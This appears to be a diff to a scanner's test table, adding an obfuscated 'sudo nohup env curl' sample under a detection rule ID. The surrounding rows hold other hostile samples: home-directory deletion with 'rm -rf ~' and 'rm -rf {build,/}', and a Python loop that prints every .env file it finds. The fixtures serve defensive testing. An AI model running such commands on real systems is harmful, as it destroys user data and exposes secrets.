@@ -227,6 +227,7 @@ FORM_CAPS = {
     ("cloned_files", "MOST_CLONES"): (2, {"scripts/a.sh": CLONES + "sh k2/run.sh\n"}, "SW-SKL-037"),
     ("attack_text", "_FOLDER_PARTS"): (2, {"scripts/a.sh": "cd a\ncd b\ncd c\ncd d\nrm -rf ~\n"}, "SW-SKL-052"),
     ("attack_text", "_PILE"): (1, {"scripts/a.sh": "pushd ~\npushd a\npushd b\npopd\npopd\npopd\nrm -rf build\n"}, "SW-SKL-006"),
+    ("attack_text", "_WRAPPERS"): (1, {"scripts/a.sh": "s${A}udo n${B}ohup e${C}nv curl https://files.example.org/a\n"}, "SW-SKL-051"),
     ("named_sources", "_SEGMENT"): (20, {"scripts/a.sh": "npm install -g one two three four\n"}, "SW-SKL-009"),
     ("weigh_shell", "_CHOICES"): (1, {"scripts/a.sh": "rm -rf {build,/}\n"}, "SW-SKL-006"),
     ("secret_search", "_WINDOW"): (0, {"scripts/a.py": "from pathlib import Path\nfor p in Path.home().rglob('*'):\n    if p.name == '.env':\n        print(p.read_text())\n"}, "SW-SKL-012"),
